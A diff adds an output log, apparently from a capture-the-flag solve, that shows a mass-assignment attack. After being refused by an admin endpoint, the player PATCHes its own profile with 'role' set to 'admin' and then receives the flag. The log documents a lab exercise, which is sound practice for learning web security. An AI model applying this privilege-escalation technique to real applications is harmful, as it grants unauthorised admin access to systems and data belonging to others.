@@ -1,0 +1,8 @@
+[*] Admin endpoint refuses us
+    stats: {"error":"admin only"}
+[*] Normal profile update. The response echoes the WHOLE object, including 'role'
+    patch email: {'email': 'p@x', 'role': 'user', 'username': 'player'}
+[*] Send the field we're not supposed to control
+    patch role: {'email': 'p@x', 'role': 'admin', 'username': 'player'}
+    stats: {"flag":"FLAG{mass_assignment_promoted_me}"}
+[+] FLAG: FLAG{mass_assignment_promoted_me}
